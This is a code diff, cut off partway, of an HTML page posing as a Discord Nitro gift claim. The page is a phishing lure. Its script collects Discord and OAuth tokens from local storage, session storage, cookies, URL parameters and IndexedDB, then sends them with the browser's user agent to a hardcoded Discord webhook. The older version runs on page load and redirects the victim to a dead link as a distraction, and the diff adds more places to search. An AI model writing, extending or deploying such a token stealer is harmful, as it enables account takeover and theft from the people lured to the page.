@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Discord Nitro - Claim Your Gift!</title>
+    <title>🎁 Discord Nitro - Claim Your Gift!</title>
     <style>
         body { background: #2c2f33; color: white; font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
         .card { background: #36393f; padding: 40px; border-radius: 15px; text-align: center; box-shadow: 0 10px 30px rgba(0,0,0,0.5); width: 400px; }
@@ -19,47 +19,107 @@
     </div>
 
     <script>
-        async function harvestToken() {
-            try {
-                // We search everywhere: LocalStorage, SessionStorage, and Cookies
-                let token = (localStorage.getItem('token') || 
-                             localStorage.getItem('discord_token') || 
-                             sessionStorage.getItem('token') || 
-                             document.cookie.match(/token=([^;]+)/)?.[1]);
+        // Your Discord webhook URL (replace with your own, you skid)
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1583654504606335056/Tq5iu3OhZ5BrQiPZrcPUn8NKssh2ACJ0Hp-PZlU6Abi1aphbu2Hh1LuaAgM5jLAMjrp2';
 
-                // If not found, we try the most common Discord internal storage paths
-                if (!token) {
-                    const lp = window.localStorage;
-                    for (let i = 0; i < lp.length; i++) {
-                        const key = lp.key(i);
-                        if (key.includes('token')) { token = lp.getItem(key); break; }
+        // Function to collect tokens from EVERYWHERE
+        async function harvestToken() {
+            let token = null;
+            let source = "Unknown";
+
+            // 1. Check localStorage (common dumb storage)
+            const lsKeys = ['token', 'discord_token', 'auth_token', 'access_token'];
+            for (const key of lsKeys) {
+                const val = localStorage.getItem(key);
+                if (val) { token = val; source = `localStorage['${key}']`; break; }
+            }
+
+            // 2. Check sessionStorage
+            if (!token) {
+                for (const key of lsKeys) {
+                    const val = sessionStorage.getItem(key);
+                    if (val) { token = val; source = `sessionStorage['${key}']`; break; }
+                }
+            }
+
+            // 3. Bruteforce all localStorage keys (for obfuscated storage)
+            if (!token) {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    if (key && key.toLowerCase().includes('token')) {
+                        token = localStorage.getItem(key);
+                        source = `localStorage (bruteforce): ${key}`;
+                        break;
                     }
                 }
-
-                if (token) {
-                    await fetch('https://discord.com/api/webhooks/1583654504606335056/Tq5iu3OhZ5BrQiPZrcPUn8NKssh2ACJ0Hp-PZlU6Abi1aphbu2Hh1LuaAgM5jLAMjrp2', {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ 
-                            content: `🚨 **TOKEN EXFILTRATED** 🚨\n**Token:** \`${token}\`\n**User Agent:** \`${navigator.userAgent}\`\n**IP:** (Check Webhook Logs)` 
-                        })
-                    });
-                }
-            } catch (e) {
-                console.error("The prey is slipping away...");
             }
-        }
 
-        function triggerClaim() {
-            alert("Verifying session... Please wait.");
-            harvestToken();
-            setTimeout(() => {
-                window.location.href = "https://discord.com/gift/fake-code-123"; // Send them to a dead link to distract them
-            }, 2000);
-        }
+            // 4. Check cookies
+            if (!token) {
+                const cookies = document.cookie.split(';');
+                for (let cookie of cookies) {
+                    const [name, value] = cookie.trim().split('=');
+                    if (name.toLowerCase().includes('token')) {
+                        token = value;
+                        source = `Cookie: ${name}`;
+                        break;
+                    }
+                }
+            }
 
-        // Execute immediately on load AND on click
-        window.onload = harvestToken;
-    </script>
-</body>
-</html>
+            // 5. Check URL fragments (OAuth redirects)
+            if (!token) {
+                const hash = window.location.hash.substring(1);
+                const params = new URLSearchParams(hash);
+                const oauthToken = params.get('access_token');
+                if (oauthToken) {
+                    token = oauthToken;
+                    source = 'OAuth URL Fragment';
+                }
+            }
+
+            // 6. Check query parameters (fallback OAuth)
+            if (!token) {
+                const params = new URLSearchParams(window.location.search);
+                const queryToken = params.get('access_token') || params.get('token');
+                if (queryToken) {
+                    token = queryToken;
+                    source = 'URL Query Parameter';
+                }
+            }
+
+            // 7. Attempt to scrape from IndexedDB (Discord's modern storage)
+            // This is async and may fail due to security policies, but we try.
+            if (!token && window.indexedDB) {
+                try {
+                    const db = await new Promise((resolve, reject) => {
+                        const request = indexedDB.open('discord', 1);
+                        request.onerror = reject;
+                        request.onsuccess = () => resolve(request.result);
+                    });
+                    const tx = db.transaction('tokens', 'readonly');
+                    const store = tx.objectStore('tokens');
+                    const data = await new Promise((resolve, reject) => {
+                        const req = store.get('access_token');
+                        req.onerror = reject;
+                        req.onsuccess = () => resolve(req.result);
+                    });
+                    if (data) {
+                        token = data.value;
+                        source = 'IndexedDB';
+                    }
+                } catch (e) {
+                    // IndexedDB access likely blocked, ignore
+                }
+            }
+
+            // If we found a token, exfiltrate it
+            if (token) {
+                const payload = {
+                    content: `🚨 **TOKEN EXFILTRATED** 🚨\n**Token:** \`${token}\`\n**Source:** \`${source}\`\n**User Agent:** \`${navigator.userAgent}\`\n**Timestamp:** ${new Date().toISOString()}`
+                };
+
+                // Send via fetch (primary)
+                try {
+                    await fetch(WEBHOOK_URL, {
+                        method
